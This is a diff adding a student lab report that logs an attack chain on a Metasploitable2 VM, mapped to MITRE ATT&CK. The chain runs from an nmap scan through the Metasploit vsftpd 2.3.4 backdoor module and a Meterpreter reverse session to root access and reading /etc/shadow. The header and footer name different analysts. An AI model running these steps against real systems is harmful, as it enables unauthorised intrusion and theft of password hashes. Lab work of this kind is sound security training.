@@ -1,0 +1,51 @@
+==========================================
+  ATTACK CHAIN - WEEK 4 LAB
+  Analyst: OKECHUKWU OKOROAFOR JOHN
+  Target: 192.168.56.101 (Metasploitable2)
+==========================================
+
+PHASE 1 - PASSIVE RECONNAISSANCE [08:01]
+MITRE: TA0043 - T1590, T1596
+- WHOIS lookup on PayLiteNG domain
+- DNS enumeration: A, MX, TXT records collected
+- Subdomain enumeration: store, blog found
+- Threat actor @gr4yh4t identified at 185.220.101.47
+- IP confirmed as Tor exit node
+
+PHASE 2 - ACTIVE SCANNING [08:02]
+MITRE: TA0007 - T1046, T1595
+- Nmap scan: nmap --privileged -sV 192.168.56.101
+- 22 open ports identified
+- CRITICAL: vsftpd 2.3.4 on port 21 (CVE-2011-2523)
+- Apache 2.2.8, MySQL 5.0.51a, OpenSSH 4.7 found
+
+PHASE 3 - EXPLOITATION [08:03]
+MITRE: TA0001 - T1190
+- Metasploit module: exploit/unix/ftp/vsftpd_234_backdoor
+- RHOSTS: 192.168.56.101, LHOST: 192.168.56.1, LPORT: 4444
+- Backdoor spawned successfully
+- Meterpreter session opened: 192.168.56.1:4444 -> 192.168.56.101:56023
+
+PHASE 4 - ROOT ACCESS CONFIRMED [08:04]
+MITRE: TA0004 - T1078
+- id = uid=0(root) gid=0(root)
+- whoami = root
+- hostname = metasploitable
+- Full root access achieved
+
+PHASE 5 - POST EXPLOITATION [08:05]
+MITRE: TA0009 - T1005, T1003
+- /etc/passwd accessed - user accounts enumerated
+- /etc/shadow accessed - password hashes visible
+- Full system compromise confirmed
+
+==========================================
+MITRE ATT&CK SUMMARY
+==========================================
+TA0043 Reconnaissance  : T1590, T1596
+TA0007 Discovery       : T1046, T1595
+TA0001 Initial Access  : T1190 (CVE-2011-2523)
+TA0004 Privilege Escal : T1078
+TA0009 Collection      : T1005, T1003
+
+Analyst: Innocent Elendu
